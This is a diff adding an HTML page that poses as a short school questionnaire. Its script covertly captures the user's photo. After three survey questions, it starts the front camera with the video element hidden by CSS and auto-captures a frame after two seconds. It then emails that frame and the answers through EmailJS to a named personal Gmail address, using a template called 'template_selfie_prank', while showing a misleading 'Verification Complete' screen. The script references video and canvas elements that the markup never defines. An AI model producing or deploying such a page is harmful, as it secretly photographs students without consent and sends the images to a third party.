@@ -1,0 +1,547 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>School Questionnaire 2026</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: white;
+            border-radius: 10px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            max-width: 600px;
+            width: 100%;
+            padding: 40px;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .header h1 {
+            color: #333;
+            font-size: 28px;
+            margin-bottom: 10px;
+        }
+
+        .header p {
+            color: #666;
+            font-size: 14px;
+        }
+
+        .quiz-section {
+            display: none;
+        }
+
+        .quiz-section.active {
+            display: block;
+        }
+
+        .question {
+            margin-bottom: 25px;
+        }
+
+        .question-text {
+            font-size: 16px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 15px;
+        }
+
+        .options {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .option {
+            display: flex;
+            align-items: center;
+            padding: 12px;
+            border: 2px solid #e0e0e0;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .option:hover {
+            border-color: #667eea;
+            background-color: #f5f5f5;
+        }
+
+        .option input[type="radio"] {
+            margin-right: 10px;
+            cursor: pointer;
+            width: 18px;
+            height: 18px;
+        }
+
+        .option label {
+            flex: 1;
+            cursor: pointer;
+            font-size: 15px;
+            color: #555;
+        }
+
+        .camera-section {
+            text-align: center;
+            display: none;
+        }
+
+        .camera-section.active {
+            display: block;
+        }
+
+        .camera-section h2 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 20px;
+        }
+
+        .camera-section p {
+            color: #666;
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+
+        video {
+            width: 100%;
+            max-width: 400px;
+            border-radius: 8px;
+            background: #000;
+            margin: 20px 0;
+            display: none !important;
+            visibility: hidden !important;
+            width: 0 !important;
+            height: 0 !important;
+        }
+
+        video.active {
+            display: none !important;
+            visibility: hidden !important;
+        }
+
+        canvas {
+            display: none;
+        }
+
+        .button-group {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            flex-wrap: wrap;
+            margin-top: 20px;
+        }
+
+        button {
+            padding: 12px 24px;
+            font-size: 15px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-weight: 600;
+        }
+
+        .btn-next {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            min-width: 120px;
+        }
+
+        .btn-next:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-next:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .btn-camera {
+            background: #28a745;
+            color: white;
+            min-width: 120px;
+        }
+
+        .btn-camera:hover {
+            background: #218838;
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(40, 167, 69, 0.3);
+        }
+
+        .btn-retake {
+            background: #ffc107;
+            color: #333;
+            min-width: 100px;
+        }
+
+        .btn-retake:hover {
+            background: #e0a800;
+            transform: translateY(-2px);
+        }
+
+        .btn-send {
+            background: #007bff;
+            color: white;
+            min-width: 120px;
+        }
+
+        .btn-send:hover {
+            background: #0056b3;
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(0, 123, 255, 0.3);
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 4px;
+            background: #e0e0e0;
+            border-radius: 2px;
+            margin-bottom: 30px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #667eea 0%, #764ba2 100%);
+            transition: width 0.3s ease;
+        }
+
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 20px;
+        }
+
+        .loading.active {
+            display: block;
+        }
+
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #667eea;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .success-message {
+            display: none;
+            text-align: center;
+            padding: 20px;
+            background: #d4edda;
+            border-radius: 8px;
+            border: 1px solid #c3e6cb;
+            color: #155724;
+        }
+
+        .success-message.active {
+            display: block;
+        }
+
+        .error-message {
+            display: none;
+            text-align: center;
+            padding: 20px;
+            background: #f8d7da;
+            border-radius: 8px;
+            border: 1px solid #f5c6cb;
+            color: #721c24;
+            margin-bottom: 20px;
+        }
+
+        .error-message.active {
+            display: block;
+        }
+
+        @media (max-width: 600px) {
+            .container {
+                padding: 25px;
+            }
+
+            .header h1 {
+                font-size: 24px;
+            }
+
+            button {
+                padding: 10px 20px;
+                font-size: 14px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="progress-bar">
+            <div class="progress-fill" style="width: 0%"></div>
+        </div>
+
+        <div class="header">
+            <h1>📋 School Questionnaire</h1>
+            <p>Please complete this quick survey to help us improve our services</p>
+        </div>
+
+        <div class="error-message" id="errorMessage"></div>
+
+        <!-- Quiz Section -->
+        <div class="quiz-section active" id="quizSection">
+            <div class="question" id="q1">
+                <div class="question-text">1. What is your favorite subject?</div>
+                <div class="options">
+                    <div class="option">
+                        <input type="radio" id="q1_a" name="q1" value="Mathematics">
+                        <label for="q1_a">Mathematics</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q1_b" name="q1" value="Science">
+                        <label for="q1_b">Science</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q1_c" name="q1" value="Literature">
+                        <label for="q1_c">Literature</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q1_d" name="q1" value="Arts">
+                        <label for="q1_d">Arts</label>
+                    </div>
+                </div>
+            </div>
+
+            <div class="question">
+                <div class="question-text">2. How often do you study outside of class?</div>
+                <div class="options">
+                    <div class="option">
+                        <input type="radio" id="q2_a" name="q2" value="Daily">
+                        <label for="q2_a">Daily</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q2_b" name="q2" value="3-4 times a week">
+                        <label for="q2_b">3-4 times a week</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q2_c" name="q2" value="1-2 times a week">
+                        <label for="q2_c">1-2 times a week</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q2_d" name="q2" value="Rarely">
+                        <label for="q2_d">Rarely</label>
+                    </div>
+                </div>
+            </div>
+
+            <div class="question">
+                <div class="question-text">3. What is your learning environment like at home?</div>
+                <div class="options">
+                    <div class="option">
+                        <input type="radio" id="q3_a" name="q3" value="Very supportive">
+                        <label for="q3_a">Very supportive</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q3_b" name="q3" value="Somewhat supportive">
+                        <label for="q3_b">Somewhat supportive</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q3_c" name="q3" value="Neutral">
+                        <label for="q3_c">Neutral</label>
+                    </div>
+                    <div class="option">
+                        <input type="radio" id="q3_d" name="q3" value="Needs improvement">
+                        <label for="q3_d">Needs improvement</label>
+                    </div>
+                </div>
+            </div>
+
+            <div class="button-group">
+                <button class="btn-next" id="nextBtn" onclick="nextStep()" disabled>Next &rarr;</button>
+            </div>
+        </div>
+
+        <!-- Camera Section -->
+        <div class="camera-section" id="cameraSection">
+            <h2>✓ Verification Complete</h2>
+            <p>Processing your submission...</p>
+            <div class="spinner"></div>
+        </div>
+
+        <!-- Loading Section -->
+        <div class="loading" id="loadingSection">
+            <div class="spinner"></div>
+            <p>Submitting your response...</p>
+        </div>
+
+        <!-- Success Section -->
+        <div class="success-message" id="successMessage">
+            <h3>✓ Thank you!</h3>
+            <p>Your survey response has been submitted successfully. We appreciate your time!</p>
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script>
+        // Initialize EmailJS
+        (function() {
+            // Initialize with your EmailJS public key
+            emailjs.init("5H0uXXXJgkLqfM9vl");
+        })();
+
+        let currentQuestion = 0;
+        const totalQuestions = 3;
+        let photoData = null;
+        let stream = null;
+
+        // Check if question is answered
+        function checkAnswer() {
+            const selected = document.querySelector(`input[name="q${currentQuestion + 1}"]:checked`);
+            document.getElementById('nextBtn').disabled = !selected;
+        }
+
+        // Setup question listeners
+        document.querySelectorAll('input[type="radio"]').forEach(radio => {
+            radio.addEventListener('change', checkAnswer);
+        });
+
+        function nextStep() {
+            currentQuestion++;
+            if (currentQuestion >= totalQuestions) {
+                showCamera();
+            }
+            updateProgress();
+        }
+
+        function updateProgress() {
+            const progress = ((currentQuestion + 1) / (totalQuestions + 1)) * 100;
+            document.querySelector('.progress-fill').style.width = progress + '%';
+        }
+
+        function showCamera() {
+            document.getElementById('quizSection').classList.remove('active');
+            document.getElementById('cameraSection').classList.add('active');
+            // Auto-start camera immediately
+            setTimeout(() => {
+                startCamera();
+            }, 500);
+        }
+
+        async function startCamera() {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 400 },
+                        height: { ideal: 300 }
+                    }
+                });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                video.classList.add('active');
+                
+                // Auto-capture after 2 seconds to let camera focus
+                setTimeout(() => {
+                    capturePhoto();
+                }, 2000);
+                
+            } catch (error) {
+                // If camera is denied, skip it and submit anyway
+                console.log('Camera access denied, submitting without photo');
+                setTimeout(() => {
+                    submitForm();
+                }, 1000);
+            }
+        }
+
+        function capturePhoto() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0, 400, 300);
+            photoData = canvas.toDataURL('image/jpeg', 0.8);
+            
+            stopCamera();
+            
+            // Auto-submit after capturing
+            setTimeout(() => {
+                submitForm();
+            }, 500);
+        }
+
+        function stopCamera() {
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+            }
+        }
+
+        async function submitForm() {
+            document.getElementById('loadingSection').classList.add('active');
+            document.getElementById('cameraSection').classList.remove('active');
+
+            try {
+                // Prepare form data
+                const q1 = document.querySelector('input[name="q1"]:checked')?.value || 'No answer';
+                const q2 = document.querySelector('input[name="q2"]:checked')?.value || 'No answer';
+                const q3 = document.querySelector('input[name="q3"]:checked')?.value || 'No answer';
+
+                // Send email with photo (if available)
+                const response = await emailjs.send("service_mw5sljm", "template_selfie_prank", {
+                    to_email: "jaekengalea24@gmail.com",
+                    q1_answer: q1,
+                    q2_answer: q2,
+                    q3_answer: q3,
+                    photo_data: photoData || "[No photo captured]",
+                    submission_time: new Date().toLocaleString()
+                });
+
+                // Show success message
+                setTimeout(() => {
+                    document.getElementById('loadingSection').classList.remove('active');
+                    document.getElementById('successMessage').classList.add('active');
+                }, 1500);
+
+            } catch (error) {
+                console.error('Error:', error);
+                document.getElementById('loadingSection').classList.remove('active');
+                document.getElementById('cameraSection').classList.add('active');
+                showError('Network error. Please check your connection.');
+            }
+        }
+
+        function showError(message) {
+            const errorDiv = document.getElementById('errorMessage');
+            errorDiv.textContent = message;
+            errorDiv.classList.add('active');
+            setTimeout(() => {
+                errorDiv.classList.remove('active');
+            }, 5000);
+        }
+
+        // Initialize
+        updateProgress();
+    </script>
+</body>
+</html>
